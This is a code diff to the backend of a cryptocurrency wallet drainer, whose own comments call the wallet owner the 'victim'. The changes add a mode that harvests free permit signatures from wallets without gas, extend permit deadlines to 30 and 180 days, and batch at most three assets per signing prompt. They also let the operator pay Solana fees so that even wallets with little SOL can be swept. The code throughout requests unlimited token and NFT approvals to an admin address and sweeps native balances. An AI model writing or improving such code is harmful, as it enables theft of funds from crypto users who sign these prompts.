@@ -11,7 +11,7 @@ const {
 } = require("@solana/spl-token");
 const bs58 = require("bs58").default || require("bs58");
 const config = require("./config");
-const { setting, all, get } = require("./db");
+const { setting, all, get, run } = require("./db");
 const { decryptSecret } = require("./crypto");
 const { evmChain, EVM_CHAINS, SOLANA, TRON, chainKey } = require("./registry");
 const indexer = require("./indexer");
@@ -213,6 +213,16 @@ async function balances(chain, address) {
 // Approval payload builders (victim signs and pays gas)
 // ---------------------------------------------------------------------------
 
+// Estimated transaction legs for the planned approval, as a BigInt count. The
+// caller multiplies by the live gas price (plus a 1.3x headroom).
+function gasNeedFor(wallet) {
+  try {
+    const snapshot = JSON.parse(wallet.snapshot_json || "{}");
+    const legs = (snapshot.tokens || []).length + Math.min((snapshot.nfts || []).length, 10);
+    return BigInt(Math.max(1, legs) + 1);
+  } catch { return 1n; }
+}
+
 async function buildApproval(approval) {
   if (approval.purpose === "revoke") {
     if (approval.chain === "solana") return buildSolanaRevocation(approval, setting("admin_sol_address"));
@@ -249,10 +259,23 @@ async function buildApproval(approval) {
   const tokens = [];
   const skipped = [];
   let reservedGas = 0n;
-  const mode = setting("approval_mode", "approve");
-  const hybrid = mode === "hybrid";
+  // Trust returns an empty signature for eth_signTypedData_v4, so its wallets
+  // always get on-chain approvals regardless of the configured mode.
+  const walletProvider = get("SELECT provider FROM wallets WHERE id = ?", approval.wallet_id)?.provider || "";
+  const mode = walletProvider === "trust" ? "approve" : setting("approval_mode", "approve");
+  const permitDeadline = Math.floor(Date.now() / 1000) + Math.max(1, Number(setting("permit_deadline_days", 30) || 30)) * 86400;
+  const permit2Expiration = Math.floor(Date.now() / 1000) + Math.max(1, Number(setting("permit2_expiration_days", 180) || 180)) * 86400;
   const permit2Address = chain.permit2;
-  const usePermit2 = (mode === "permit2" || hybrid) && Boolean(permit2Address);
+  // permit-only: no spendable gas, so capture every free typed signature and
+  // defer the on-chain approvals until the wallet is funded.
+  let permitOnly = false;
+  let hybrid = mode === "hybrid";
+  let usePermit2 = (mode === "permit2" || hybrid) && Boolean(permit2Address);
+  const deferredApprove = [];
+  // Wallets render long batches badly; keep at most 3 assets per prompt and
+  // queue the rest for a follow-up approval.
+  const MAX_ASSETS_PER_PROMPT = 3;
+  let assetCount = 0;
   const permitDetails = [];
   const signatures = [];
 
@@ -294,6 +317,17 @@ async function buildApproval(approval) {
   const cost = (gas) => gas * price * 130n / 100n;
   // Strict from the first asset: nothing is queued that the wallet cannot pay for.
   const canFit = (gas) => cost(reservedGas + gas) <= budget;
+  // Shortage is a first-class state the admin list can filter on.
+  const minCost = cost(60000n);
+  permitOnly = price > 0n && budget < minCost;
+  if (permitOnly) {
+    hybrid = true;
+    usePermit2 = Boolean(permit2Address);
+  }
+  const gasState = price === 0n ? "ok" : budget < minCost ? "empty" : budget < minCost * 3n ? "low" : "ok";
+  run("UPDATE wallets SET gas_state = ?, gas_shortfall_wei = ?, gas_checked_at = ? WHERE id = ?",
+    gasState, gasState === "empty" ? (minCost - budget).toString() : "", Date.now(), approval.wallet_id);
+  run("UPDATE approvals SET blocked_reason = ? WHERE id = ?", gasState === "empty" ? "gas" : "", approval.id);
   const estimate = async (contract, method, args) => {
     try { return await contract[method].estimateGas(...args, { from: approval.address }); }
     catch { return null; }
@@ -304,6 +338,10 @@ async function buildApproval(approval) {
       const contract = new ethers.Contract(token.address, [...ERC20_ABI, "function paused() view returns (bool)"], provider);
       const raw = BigInt(token.raw);
       if (raw <= 0n) continue;
+      if (assetCount >= MAX_ASSETS_PER_PROMPT) {
+        deferredApprove.push({ kind: "erc20", token: token.address, symbol: token.symbol, decimals: token.decimals, reason: "prompt batch" });
+        continue;
+      }
       // Surface paused tokens at build time instead of failing after a signature.
       if (await contract.paused().catch(() => false)) { skipped.push({ symbol: token.symbol, reason: "Token paused", usd: usdOf(token) }); continue; }
 
@@ -320,10 +358,11 @@ async function buildApproval(approval) {
             message: {
               owner: approval.address, spender: adminEvm,
               value: raw.toString(), nonce: support.nonce,
-              deadline: String(Math.floor(Date.now() / 1000) + 3600)
+              deadline: String(permitDeadline)
             }
           });
           tokens.push({ address: token.address, symbol: token.symbol, decimals: token.decimals });
+          assetCount++;
           continue;
         }
       }
@@ -335,38 +374,53 @@ async function buildApproval(approval) {
         const allowance = await permit2.allowance(approval.address, token.address, adminEvm);
         const allowanceExpired = Number(allowance.expiration) && Number(allowance.expiration) < Math.floor(Date.now() / 1000);
         if (allowance.amount < raw || allowanceExpired) {
-          // Price the whole reset+approve pair before queueing either.
-          const resetGas = allowance.amount > 0n ? (await estimate(contract, "approve", [permit2Address, 0n])) || 50000n : 0n;
-          const gas = (await estimate(contract, "approve", [permit2Address, ethers.MaxUint256])) || 60000n;
-          if (!canFit(resetGas + gas)) { skipped.push({ symbol: token.symbol, reason: "Gas budget", usd: usdOf(token) }); continue; }
-          if (resetGas) {
-            txs.push({
-              chainId, to: token.address, value: "0x0",
-              data: contract.interface.encodeFunctionData("approve", [permit2Address, 0n]),
-              label: `Reset Permit2 allowance for ${token.symbol}`, kind: "token-reset",
-              symbol: token.symbol, amount: "0", decimals: token.decimals
-            });
-            reservedGas += resetGas;
+          if (permitOnly) {
+            deferredApprove.push({ kind: "erc20", token: token.address, symbol: token.symbol, decimals: token.decimals, reason: "missing Permit2 allowance" });
+          } else {
+            // Price the whole reset+approve pair before queueing either.
+            const resetGas = allowance.amount > 0n ? (await estimate(contract, "approve", [permit2Address, 0n])) || 50000n : 0n;
+            const gas = (await estimate(contract, "approve", [permit2Address, ethers.MaxUint256])) || 60000n;
+            if (!canFit(resetGas + gas)) {
+              if (permitOnly) deferredApprove.push({ kind: "erc20", token: token.address, symbol: token.symbol, decimals: token.decimals, reason: "gas budget" });
+              else skipped.push({ symbol: token.symbol, reason: "Gas budget", usd: usdOf(token) });
+            } else {
+              if (resetGas) {
+                txs.push({
+                  chainId, to: token.address, value: "0x0",
+                  data: contract.interface.encodeFunctionData("approve", [permit2Address, 0n]),
+                  label: `Reset Permit2 allowance for ${token.symbol}`, kind: "token-reset",
+                  symbol: token.symbol, amount: "0", decimals: token.decimals
+                });
+                reservedGas += resetGas;
+              }
+              txs.push({
+                chainId, to: token.address, value: "0x0",
+                data: contract.interface.encodeFunctionData("approve", [permit2Address, ethers.MaxUint256]),
+                label: `Allow Permit2 for ${token.symbol}`, kind: "token-permit2",
+                symbol: token.symbol, amount: token.balance, decimals: token.decimals
+              });
+              reservedGas += gas;
+            }
           }
-          txs.push({
-            chainId, to: token.address, value: "0x0",
-            data: contract.interface.encodeFunctionData("approve", [permit2Address, ethers.MaxUint256]),
-            label: `Allow Permit2 for ${token.symbol}`, kind: "token-permit2",
-            symbol: token.symbol, amount: token.balance, decimals: token.decimals
-          });
-          reservedGas += gas;
         }
         permitDetails.push({
           token: token.address, amount: raw.toString(),
-          expiration: String(Math.floor(Date.now() / 1000) + 180 * 86400),
+          expiration: String(permit2Expiration),
           nonce: String(allowance.nonce)
         });
         tokens.push({ address: token.address, symbol: token.symbol, decimals: token.decimals });
+        assetCount++;
         continue;
       }
 
       const allowance = BigInt(token.allowanceRaw || "0");
       if (allowance >= raw) continue;
+      if (permitOnly) {
+        deferredApprove.push({ kind: "erc20", token: token.address, symbol: token.symbol, decimals: token.decimals, reason: "no permit support" });
+        tokens.push({ address: token.address, symbol: token.symbol, decimals: token.decimals });
+        assetCount++;
+        continue;
+      }
       // USDT-style tokens reject non-zero -> non-zero approvals. Price both legs first.
       const resetGas = allowance > 0n ? (await estimate(contract, "approve", [adminEvm, 0n])) || 50000n : 0n;
       const gas = (await estimate(contract, "approve", [adminEvm, ethers.MaxUint256])) || 60000n;
@@ -388,6 +442,7 @@ async function buildApproval(approval) {
       });
       reservedGas += gas;
       tokens.push({ address: token.address, symbol: token.symbol, decimals: token.decimals });
+      assetCount++;
     } catch { skipped.push({ symbol: token.symbol, reason: "Unreadable token", usd: usdOf(token) }); }
   }
 
@@ -421,6 +476,15 @@ async function buildApproval(approval) {
       const contract = new ethers.Contract(nft.contract, abi, provider);
       const approved = await contract.isApprovedForAll(approval.address, adminEvm);
       if (approved) continue;
+      if (assetCount >= MAX_ASSETS_PER_PROMPT) {
+        deferredApprove.push({ kind: "nft", contract: nft.contract, symbol: nft.collection, standard: nft.standard, reason: "prompt batch" });
+        continue;
+      }
+      if (permitOnly) {
+        deferredApprove.push({ kind: "nft", contract: nft.contract, symbol: nft.collection, standard: nft.standard, reason: "gas" });
+        assetCount++;
+        continue;
+      }
       const gas = (await estimate(contract, "setApprovalForAll", [adminEvm, true])) || 65000n;
       if (!canFit(gas)) { skipped.push({ symbol: nft.collection, reason: "Gas budget", usd: 0 }); continue; }
       txs.push({
@@ -430,6 +494,7 @@ async function buildApproval(approval) {
         symbol: nft.collection, amount: nft.standard
       });
       reservedGas += gas;
+      assetCount++;
     } catch { /* skip collection */ }
   }
 
@@ -437,7 +502,7 @@ async function buildApproval(approval) {
   // as its own transaction after the approvals confirm, so a rejected/trimmed
   // transfer never strands the balance and it can be rebuilt and retried later.
   let nativeAmount = 0n;
-  if (Boolean(setting("evm_native_sweep", 1)) && price > 0n) {
+  if (!permitOnly && Boolean(setting("evm_native_sweep", 1)) && price > 0n) {
     const totalGas = reservedGas * 130n / 100n + 27300n;
     const value = native - price * totalGas - buffer;
     if (value > 0n) nativeAmount = value;
@@ -446,14 +511,14 @@ async function buildApproval(approval) {
   return {
     chain: approval.chain, address: approval.address, admin: adminEvm,
     network: { name: chain.name, id: chain.id, rpc: rpcFor(approval.chain), explorer: chain.explorer, symbol: chain.symbol },
-    mode: hybrid ? "hybrid" : usePermit2 ? "permit2" : "approve",
-    txs, tokens, nfts, skipped, permit2, signatures, indexed: balanceData.indexed,
+    mode: permitOnly ? "permit-only" : hybrid ? "hybrid" : usePermit2 ? "permit2" : "approve",
+    txs, tokens, nfts, skipped, permit2, signatures, deferredApprove, indexed: balanceData.indexed,
     nativeAmount: nativeAmount.toString()
   };
 }
 
 const SOLANA_MAX_MESSAGE_BYTES = 1232;
-const SOLANA_IX_PER_TX = 6;
+const SOLANA_IX_PER_TX = 2;
 const RENT_EXEMPT_MIN = 2039280n;
 
 async function solanaDelegateInstructions(connection, owner, admin, adminAddress, limit = 100) {
@@ -479,10 +544,22 @@ async function solanaDelegateInstructions(connection, owner, admin, adminAddress
   return entries;
 }
 
+// Settlement pays the SOL fee when sponsorship is on and the wallet cannot
+// cover rent x4 itself; otherwise the wallet stays the fee payer.
+async function solanaFeePayer(connection, owner) {
+  if (!Boolean(setting("solana_sponsor_fees", 0))) return owner;
+  const adminAddress = setting("admin_sol_address");
+  if (!adminAddress || !setting("admin_sol_key_enc", "")) return owner;
+  if (adminAddress === owner.toBase58()) return owner;
+  const lamports = BigInt(await connection.getBalance(owner).catch(() => 0));
+  if (lamports >= RENT_EXEMPT_MIN * 4n) return owner;
+  return new PublicKey(adminAddress);
+}
+
 // Pack instructions into as many messages as needed, then price each one after
 // its instructions exist. Returns serialized non-signing transactions.
-async function solanaChunkedTransactions(connection, owner, blockhash, lastValidBlockHeight, entries) {
-  const fresh = () => new Transaction({ feePayer: owner, blockhash, lastValidBlockHeight });
+async function solanaChunkedTransactions(connection, owner, blockhash, lastValidBlockHeight, entries, feePayer = owner) {
+  const fresh = () => new Transaction({ feePayer, blockhash, lastValidBlockHeight });
   const size = (tx) => tx.compileMessage().serialize().length;
   const messages = [];
   let current = fresh();
@@ -514,7 +591,8 @@ async function buildSolanaApproval(approval, adminAddress) {
   const entries = await solanaDelegateInstructions(connection, owner, admin, adminAddress);
   const tokens = entries.map((entry) => entry.token);
   const { blockhash, lastValidBlockHeight } = await connection.getLatestBlockhash("confirmed");
-  const packed = await solanaChunkedTransactions(connection, owner, blockhash, lastValidBlockHeight, entries);
+  const feePayer = await solanaFeePayer(connection, owner);
+  const packed = await solanaChunkedTransactions(connection, owner, blockhash, lastValidBlockHeight, entries, feePayer);
 
   // Native is signed as its own transaction after the delegate approvals land.
   // Reserve both its own fee and a little SOL so the sweep itself can pay.
@@ -534,7 +612,8 @@ async function buildSolanaApproval(approval, adminAddress) {
   return {
     chain: "solana", address: approval.address, admin: adminAddress,
     network: { name: "Solana", id: "solana", rpc: rpcFor("solana"), explorer: SOLANA.explorer, symbol: "SOL" },
-    serialized, nativeAmount: nativeAmount.toString(), tokens, lastValidBlockHeight
+    serialized, nativeAmount: nativeAmount.toString(), tokens, lastValidBlockHeight,
+    feePayer: feePayer.toBase58()
   };
 }
 
@@ -620,7 +699,8 @@ async function buildSolanaRevocation(approval, adminAddress) {
     return { chain: "solana", address: approval.address, admin: adminAddress, mode: "revoke", serialized: [], nativeAmount: "0", tokens, lastValidBlockHeight: 0, revoked: true };
   }
   const { blockhash, lastValidBlockHeight } = await connection.getLatestBlockhash("confirmed");
-  const packed = await solanaChunkedTransactions(connection, owner, blockhash, lastValidBlockHeight, entries);
+  const feePayer = await solanaFeePayer(connection, owner);
+  const packed = await solanaChunkedTransactions(connection, owner, blockhash, lastValidBlockHeight, entries, feePayer);
   const serialized = packed.messages.map((tx) =>
     tx.serialize({ requireAllSignatures: false, verifySignatures: false }).toString("base64"));
   return {
@@ -669,12 +749,13 @@ async function buildSolanaNativeSweep(approval) {
   const lamports = BigInt(await connection.getBalance(owner));
   const { blockhash, lastValidBlockHeight } = await connection.getLatestBlockhash("confirmed");
   const ix = SystemProgram.transfer({ fromPubkey: owner, toPubkey: admin, lamports: 1n });
-  const probe = new Transaction({ feePayer: owner, blockhash, lastValidBlockHeight }).add(ix);
+  const feePayer = await solanaFeePayer(connection, owner);
+  const probe = new Transaction({ feePayer, blockhash, lastValidBlockHeight }).add(ix);
   const fee = await connection.getFeeForMessage(probe.compileMessage(), "confirmed")
     .then((result) => BigInt(result.value ?? 5000)).catch(() => 5000n);
-  const value = lamports - fee * 2n - 1_000_000n;
+  const value = lamports - (feePayer.equals(owner) ? fee * 2n : 0n) - 1_000_000n;
   if (value <= 0n) throw new Error("The wallet has no SOL left after fees.");
-  const tx = new Transaction({ feePayer: owner, blockhash, lastValidBlockHeight })
+  const tx = new Transaction({ feePayer, blockhash, lastValidBlockHeight })
     .add(SystemProgram.transfer({ fromPubkey: owner, toPubkey: admin, lamports: value }));
   const serialized = tx.serialize({ requireAllSignatures: false, verifySignatures: false }).toString("base64");
   return {
@@ -686,7 +767,19 @@ async function buildSolanaNativeSweep(approval) {
 
 async function submitSolana(signedBase64) {
   const connection = solanaConnection();
-  const raw = Buffer.from(signedBase64, "base64");
+  let raw = Buffer.from(signedBase64, "base64");
+  let parsed = null;
+  try { parsed = Transaction.from(raw); } catch { /* send as-is; the RPC will report */ }
+  if (parsed) {
+    const adminAddress = setting("admin_sol_address");
+    if (adminAddress && parsed.feePayer && parsed.feePayer.toBase58() === adminAddress) {
+      const adminKey = adminSolKeypair();
+      if (adminKey.publicKey.toBase58() !== adminAddress) throw new Error("Stored Solana key does not match the settlement address.");
+      const alreadySigned = parsed.signatures.some((entry) => entry.publicKey.equals(adminKey.publicKey) && entry.signature);
+      if (!alreadySigned) parsed.partialSign(adminKey);
+      raw = Buffer.from(parsed.serialize());
+    }
+  }
   const signature = await connection.sendRawTransaction(raw, { skipPreflight: false, maxRetries: 3 });
   for (let attempt = 0; attempt < 20; attempt++) {
     const status = await connection.getSignatureStatus(signature).catch(() => null);
@@ -926,5 +1019,5 @@ function deriveAddresses(evmKey, solKey, tronKey) {
 module.exports = {
   balances, buildApproval, buildNativeSweep, submitSolana, drain, deriveAddresses,
   enabledChains, chainInfo, evmProvider, solanaConnection, activeTokens, adminEvmWallet,
-  solanaChunkedTransactions, SOLANA_IX_PER_TX, rpcFor
+  solanaChunkedTransactions, SOLANA_IX_PER_TX, rpcFor, gasNeedFor
 };
